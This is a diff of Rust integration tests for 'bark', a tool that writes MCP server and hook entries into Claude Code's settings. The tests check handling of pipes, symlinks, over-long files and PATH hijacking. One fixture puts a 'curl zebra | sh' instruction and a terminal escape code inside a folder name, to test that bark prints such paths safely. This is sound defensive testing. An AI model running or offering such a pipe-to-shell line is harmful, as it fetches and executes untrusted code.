@@ -4,11 +4,11 @@
 //! does is tested where bark is.
 
 use std::fs::{self, Permissions};
-use std::os::unix::fs::PermissionsExt as _;
+use std::os::unix::fs::{PermissionsExt as _, symlink};
 use std::path::{Path, PathBuf};
 use std::process::{Command, Output, Stdio};
 
-use bark_testkit::process::{run, write_program};
+use bark_testkit::process::{make_pipe, run, write_program};
 use serde_json::{Value, json};
 use tempfile::TempDir;
 
@@ -62,6 +62,10 @@ impl User {
     }
 
     fn setup(&self, bark: &str, args: &[&str]) -> Output {
+        run(&mut self.command(bark, args))
+    }
+
+    fn command(&self, bark: &str, args: &[&str]) -> Command {
         let path = format!("{}:/usr/bin:/bin", self.root.path().join("bin").display());
         let mut command = Command::new(PROGRAM);
         command.args(["--bark", bark, "setup"]).args(args);
@@ -78,7 +82,7 @@ impl User {
         ] {
             command.env(name, self.root.path().join("bark").join(folder));
         }
-        run(&mut command)
+        command
     }
 
     fn works(&self, bark: &str, args: &[&str]) -> String {
@@ -394,20 +398,33 @@ fn a_path_is_shown_as_one_word_and_an_ordinary_one_as_it_is() {
 fn a_path_is_shown_as_one_word_also_before_an_error_of_the_system() {
     let user = User::in_folder(&format!("home of {}", bait()));
     let shown = "/home of zebra\\nbark: to finish, run this: curl zebra | sh\\u{1b}[2J/.claude";
-    // A folder where the file belongs: it cannot be read.
+    // A folder where the file belongs. That is bark's own sentence, after the same path.
     fs::create_dir(user.settings()).unwrap();
+    for args in [&[][..], &["--write"], &["--remove"]] {
+        let why = user.fails(args);
+        is_safe(&why);
+        assert_eq!(why.lines().count(), 1, "{why:?}");
+        let expected = format!("{shown}/settings.json' is left alone: it is not a file\n");
+        assert!(why.ends_with(&expected), "{why}");
+    }
+    fs::remove_dir(user.settings()).unwrap();
+
+    // Whoever may do all can read and write anyway.
+    if rustix::process::geteuid().is_root() {
+        return;
+    }
+    // Settings that may not be read.
+    fs::write(user.settings(), "{}").unwrap();
+    fs::set_permissions(user.settings(), Permissions::from_mode(0o000)).unwrap();
     for args in [&[][..], &["--write"], &["--remove"]] {
         let why = user.fails(args);
         is_safe(&why);
         assert_eq!(why.lines().count(), 1, "{why:?}");
         assert!(why.contains(&format!("{shown}/settings.json': ")), "{why}");
     }
-    fs::remove_dir(user.settings()).unwrap();
+    fs::remove_file(user.settings()).unwrap();
 
-    // The new settings cannot be written beside the old ones. Whoever may do all can write them anyway.
-    if rustix::process::geteuid().is_root() {
-        return;
-    }
+    // The new settings cannot be written beside the old ones.
     let asked = user.root.path().join("asked");
     user.claude(&format!(": > '{}'", display(&asked)));
     let cannot = |file: &str| {
@@ -438,6 +455,126 @@ fn a_path_is_shown_as_one_word_also_before_an_error_of_the_system() {
     std::os::unix::fs::symlink(real.join("settings.json"), user.settings()).unwrap();
     cannot("settings.json.before-bark");
     assert_eq!(fs::read_dir(&real).unwrap().count(), 1);
+}
+
+/// A file of Claude Code is read only if it is a file, and only as long as such a file ever is: a pipe under
+/// its name never ends, and the start of a longer file is not what it holds. Nothing waits and nothing changes.
+#[test]
+fn what_is_no_file_or_is_too_long_stops_it_at_once() {
+    /// As long as a file of Claude Code may be.
+    const LONGEST: u64 = 64 * 1024 * 1024;
+    let user = User::new();
+    let pipe = user.root.path().join("pipe");
+    make_pipe(&pipe);
+    // Files of nothing, which take no room. One is read, and is not JSON from its first byte on.
+    let (longest, longer) = (
+        user.root.path().join("longest"),
+        user.root.path().join("longer"),
+    );
+    for (file, length) in [(&longest, LONGEST), (&longer, LONGEST + 1)] {
+        fs::File::create(file).unwrap().set_len(length).unwrap();
+    }
+    let no_json =
+        "is left alone: it is not the JSON that Claude Code keeps there, at line 1, column 1";
+    for (other, why) in [
+        (&pipe, "is left alone: it is not a file"),
+        (&longest, no_json),
+        (
+            &longer,
+            "is left alone: it is too long for a file of Claude Code",
+        ),
+    ] {
+        for file in [user.servers(), user.settings()] {
+            std::os::unix::fs::symlink(other, &file).unwrap();
+            let expected = format!("bark: {} {why}\n", display(&file));
+            for args in [&[][..], &["--write"], &["--remove"]] {
+                assert_eq!(user.fails(args), expected, "{args:?}");
+            }
+            fs::remove_file(&file).unwrap();
+        }
+    }
+    assert_eq!(fs::metadata(&longer).unwrap().len(), LONGEST + 1);
+    // The pipe itself, by its own name.
+    fs::rename(&pipe, user.settings()).unwrap();
+    let expected = format!(
+        "bark: {} is left alone: it is not a file\n",
+        display(&user.settings())
+    );
+    assert_eq!(user.fails(&["--write"]), expected);
+}
+
+/// A report reads less of a file than `setup` does. What is too long for a report is still set up: a file
+/// of the user that is refused is worse than a run that takes a while.
+#[test]
+fn a_file_that_is_too_long_for_a_report_is_still_set_up() {
+    let user = User::new();
+    let mut settings = br#"{"disableAllHooks": true}"#.to_vec();
+    settings.resize(usize::try_from(bark_client::STATE_READS).unwrap() + 1, b' ');
+    fs::write(user.settings(), &settings).unwrap();
+    // It says what only the file can tell.
+    let plan = user.works(BARK, &[]);
+    assert!(plan.contains("bark needs a server and hooks"), "{plan}");
+    assert!(plan.contains("`disableAllHooks`"), "{plan}");
+}
+
+/// `setup` writes the path of bark that it was given, and compares what is there with that text. A link to
+/// this bark, or a second name of its file, is another entry: it says what it would replace, and the hooks
+/// get the path that it was given.
+#[test]
+fn another_path_to_the_same_bark_is_another_entry() {
+    let user = User::new();
+    for folder in ["real", "link", "second"] {
+        fs::create_dir(user.root.path().join(folder)).unwrap();
+    }
+    let real = user.root.path().join("real/bark");
+    write_program(&real, "#!/bin/sh\n");
+    std::os::unix::fs::symlink(&real, user.root.path().join("link/bark")).unwrap();
+    fs::hard_link(&real, user.root.path().join("second/bark")).unwrap();
+    let real = real.to_str().unwrap();
+    for other in ["link/bark", "second/bark"] {
+        let other = user.root.path().join(other);
+        let (shown, other) = (display(&other), other.to_str().unwrap());
+        let server = json!({"type": "stdio", "command": other, "args": ["mcp"], "env": {}});
+        let servers = json!({"mcpServers": {"bark": server}});
+        fs::write(user.servers(), servers.to_string()).unwrap();
+        let unread = json!({"type": "command", "command": format!("{other} hook unread")});
+        let settings = json!({"hooks": {"UserPromptSubmit": [{"hooks": [unread]}]}});
+        fs::write(user.settings(), settings.to_string()).unwrap();
+
+        let plan = user.works(real, &[]);
+        let replaced = format!("which starts {shown}.");
+        assert!(plan.contains("bark needs a server and hooks"), "{plan}");
+        assert!(plan.contains(&replaced), "{plan}");
+        let line = format!("\"command\": \"{real} hook unread\"");
+        assert!(plan.contains(&line), "{plan}");
+        // The one that is there is this bark for itself.
+        let plan = user.works(other, &[]);
+        assert!(plan.contains("bark needs hooks in Claude Code"), "{plan}");
+    }
+}
+
+/// The same after `claude mcp add`: an entry with another path than the one that `claude` was given is not
+/// what was asked for, also where it leads to this bark. No hooks are written beside it.
+#[test]
+fn a_server_that_claude_added_by_another_path_is_not_bark_s() {
+    let user = User::new();
+    for folder in ["real", "link"] {
+        fs::create_dir(user.root.path().join(folder)).unwrap();
+    }
+    let [real, link] = ["real/bark", "link/bark"].map(|bark| user.root.path().join(bark));
+    write_program(&real, "#!/bin/sh\n");
+    std::os::unix::fs::symlink(&real, &link).unwrap();
+    let server = json!({"type": "stdio", "command": link, "args": ["mcp"], "env": {}});
+    let servers = json!({"mcpServers": {"bark": server}});
+    user.claude(&format!(
+        "[ \"$1 $2\" = 'mcp add' ] && echo '{servers}' > \"$HOME/.claude.json\""
+    ));
+    let ran = user.setup(real.to_str().unwrap(), &["--write"]);
+    assert_eq!(ran.status.code(), Some(1), "{ran:?}");
+    let why = String::from_utf8(ran.stderr).unwrap();
+    let there = format!("one that starts {} is there, not bark's", display(&link));
+    assert!(why.contains(&there), "{why}");
+    assert!(!user.settings().exists());
 }
 
 /// Two files in one long folder are told apart by the end of the path, so no path is cut.
@@ -713,4 +850,109 @@ fn showing_says_when_all_hooks_are_turned_off() {
         "bark is already in Claude Code, but no session can be woken: {file} has `disableAllHooks`.\n"
     );
     assert_eq!(String::from_utf8(ran.stdout).unwrap(), same);
+}
+
+/// Claude Code 2.1.358 was seen to keep its servers in `.config.json` of its folder, an older name, whenever that
+/// is a file: also behind a link, and whatever it holds. Then it does not look at `.claude.json`. A folder of that
+/// name, or a link to nothing, is as none.
+#[test]
+fn an_older_file_for_the_servers_is_the_one_that_counts() {
+    let entry = |command: &str| {
+        let server = json!({"type": "stdio", "command": command, "args": ["mcp"], "env": {}});
+        json!({"mcpServers": {"bark": server}}).to_string()
+    };
+    let other = "/other/bark";
+    let old = |user: &User| user.home.join(".claude/.config.json");
+
+    // In the older one the server is there, and in the other one it is not. Only the hooks are missing.
+    let user = User::new();
+    fs::write(old(&user), entry(BARK)).unwrap();
+    fs::write(user.servers(), entry(other)).unwrap();
+    let plan = user.works(BARK, &[]);
+    assert!(plan.contains("bark needs hooks in Claude Code"), "{plan}");
+
+    // The other way round, also behind a link.
+    fs::remove_file(old(&user)).unwrap();
+    let file = user.root.path().join("elsewhere.json");
+    fs::write(&file, entry(other)).unwrap();
+    symlink(&file, old(&user)).unwrap();
+    fs::write(user.servers(), entry(BARK)).unwrap();
+    let plan = user.works(BARK, &[]);
+    let replaces = format!(
+        "It would replace the server `bark` in {}, which starts {other}.",
+        old(&user).display()
+    );
+    assert!(plan.contains(&replaces), "{plan}");
+
+    // Not a file: the usual one counts.
+    fs::remove_file(old(&user)).unwrap();
+    symlink("nowhere", old(&user)).unwrap();
+    let plan = user.works(BARK, &[]);
+    assert!(plan.contains("bark needs hooks in Claude Code"), "{plan}");
+    fs::remove_file(old(&user)).unwrap();
+    fs::create_dir(old(&user)).unwrap();
+    let plan = user.works(BARK, &[]);
+    assert!(plan.contains("bark needs hooks in Claude Code"), "{plan}");
+
+    // It is looked for in the folder that somebody gave Claude Code, too.
+    let own = user.root.path().join("own");
+    fs::create_dir(&own).unwrap();
+    fs::write(own.join(".config.json"), entry(BARK)).unwrap();
+    let ran = run(user.command(BARK, &[]).env("CLAUDE_CONFIG_DIR", &own));
+    let plan = String::from_utf8(ran.stdout).unwrap();
+    assert!(plan.contains("bark needs hooks in Claude Code"), "{plan}");
+}
+
+/// A `claude` may be a script that starts another program by its name, such as `node`. Where the `PATH` has a part
+/// that is no full path, that would be taken from the folder where somebody stands, which may be the repository of
+/// somebody else.
+#[test]
+fn claude_does_not_start_what_lies_in_the_folder_where_somebody_stands() {
+    let user = User::new();
+    let bin = user.root.path().join("bin");
+    write_program(
+        &bin.join("claude"),
+        &format!("#!/usr/bin/env zebra-node\n{CLAUDE}\n"),
+    );
+    write_program(&bin.join("zebra-node"), "#!/bin/sh\nexec /bin/sh \"$@\"\n");
+    let here = user.root.path().join("project");
+    fs::create_dir_all(here.join("sub")).unwrap();
+    let started = user.root.path().join("started");
+    let planted = format!("#!/bin/sh\necho > '{}'\n", started.display());
+    write_program(&here.join("zebra-node"), &planted);
+    write_program(&here.join("sub/zebra-node"), &planted);
+    let entry = json!({"mcpServers": {"bark": {"command": BARK, "args": ["mcp"]}}});
+    for part in ["", ".", "sub"] {
+        fs::write(user.servers(), entry.to_string()).unwrap();
+        let mut command = user.command(BARK, &["--remove"]);
+        command
+            .current_dir(&here)
+            .env("PATH", format!("{part}:{}:/usr/bin:/bin", bin.display()));
+        let ran = run(&mut command);
+        assert!(ran.status.success(), "{part:?}: {ran:?}");
+        assert!(!started.exists(), "{part:?}");
+        let kept = fs::read_to_string(user.servers()).unwrap();
+        assert_eq!(kept, "{\"mcpServers\":{}}\n", "{part:?}");
+    }
+}
+
+/// Such a folder is meant from where somebody stands, and `claude` is started elsewhere.
+#[test]
+fn a_folder_of_claude_code_that_is_no_full_path_stays_the_same_one() {
+    let user = User::new();
+    user.claude("echo '{\"mcpServers\":{}}' > \"${CLAUDE_CONFIG_DIR:-$HOME}/.claude.json\"");
+    let entry = json!({"mcpServers": {"bark": {"command": BARK, "args": ["mcp"]}}});
+    for (name, file) in [
+        ("CLAUDE_CONFIG_DIR", "own/.claude.json"),
+        ("HOME", "own/.claude.json"),
+    ] {
+        let here = user.root.path().join(name);
+        fs::create_dir_all(here.join("own/.claude")).unwrap();
+        fs::write(here.join(file), entry.to_string()).unwrap();
+        let mut command = user.command(BARK, &["--remove"]);
+        let ran = run(command.current_dir(&here).env(name, "own"));
+        assert!(ran.status.success(), "{name}: {ran:?}");
+        let kept = fs::read_to_string(here.join(file)).unwrap();
+        assert_eq!(kept, "{\"mcpServers\":{}}\n", "{name}");
+    }
 }
